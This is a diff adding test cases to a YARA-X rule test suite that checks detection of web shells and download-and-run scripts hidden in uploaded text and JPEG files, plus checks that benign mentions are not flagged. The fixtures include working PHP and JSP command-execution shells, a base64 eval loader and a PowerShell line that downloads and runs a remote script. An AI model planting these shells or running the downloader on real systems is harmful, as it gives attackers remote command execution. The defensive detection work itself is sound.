@@ -295,6 +295,80 @@ describe('Phase P15: YARA-X Integration & Rules DoD Test Suite', () => {
   });
 
   // ============================================================
+  // 4b. Upload-threat rules (upload_threats.yar): web shells hidden in allowed file types
+  // ============================================================
+  it('detects web shells and download-and-run scripts hidden in allowed file types', async () => {
+    const php = "<?php if (isset($_GET['cmd'])) { system($_GET['cmd']); } ?>";
+    const jpegComment = Buffer.concat([
+      Buffer.from([0xff, 0xd8, 0xff, 0xfe, 0x00, php.length + 2]),
+      Buffer.from(php),
+      Buffer.from([0xff, 0xd9]),
+    ]);
+    const cases: { name: string; body: Buffer | string; rule: string; severity: string }[] = [
+      {
+        name: 'notes.txt',
+        body: `Team notes\n${php}\n`,
+        rule: 'SUG_Webshell_PHP_Command_Execution',
+        severity: 'CRITICAL',
+      },
+      {
+        name: 'photo.jpg',
+        body: jpegComment,
+        rule: 'SUG_Webshell_PHP_Command_Execution',
+        severity: 'CRITICAL',
+      },
+      {
+        name: 'loader.txt',
+        body: '<?php eval(base64_decode($x)); ?>',
+        rule: 'SUG_Webshell_PHP_Obfuscated_Eval',
+        severity: 'CRITICAL',
+      },
+      {
+        name: 'page.txt',
+        body: '<% Runtime.getRuntime().exec(request.getParameter("c")); %>',
+        rule: 'SUG_Webshell_JSP_ASPX_Command_Execution',
+        severity: 'CRITICAL',
+      },
+      {
+        name: 'run.txt',
+        body: "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.10/a.ps1')",
+        rule: 'SUG_Suspicious_Script_Downloader',
+        severity: 'MEDIUM',
+      },
+    ];
+    for (const c of cases) {
+      const f = path.join(testTmpDir, `${crypto.randomUUID()}-${c.name}`);
+      await fs.promises.writeFile(f, c.body);
+      try {
+        const result = await yaraScanner.scanFile(f);
+        expect(result.status, c.name).toBe('MATCH');
+        const m = result.matches.find((x) => x.identifier === c.rule);
+        expect(m, c.name).toBeDefined();
+        expect(m!.meta.severity).toBe(c.severity);
+      } finally {
+        await fs.promises.rm(f, { force: true });
+      }
+    }
+  });
+
+  it('does not flag documents that merely mention commands or PHP functions', async () => {
+    const benign = [
+      'Use the system() call carefully; never pass $_GET values to it.',
+      'The PowerShell cmdlet Invoke-WebRequest downloads a page.',
+      '<?php echo "Hello world"; ?>',
+    ];
+    for (const body of benign) {
+      const f = path.join(testTmpDir, `${crypto.randomUUID()}.txt`);
+      await fs.promises.writeFile(f, body);
+      try {
+        expect((await yaraScanner.scanFile(f)).status, body).toBe('CLEAN');
+      } finally {
+        await fs.promises.rm(f, { force: true });
+      }
+    }
+  });
+
+  // ============================================================
   // 5. fp-01: Benign Corpus False-Positive Gate
   // ============================================================
   it('fp-01: produces 0 false positives across all files in the curated benign corpus', async () => {
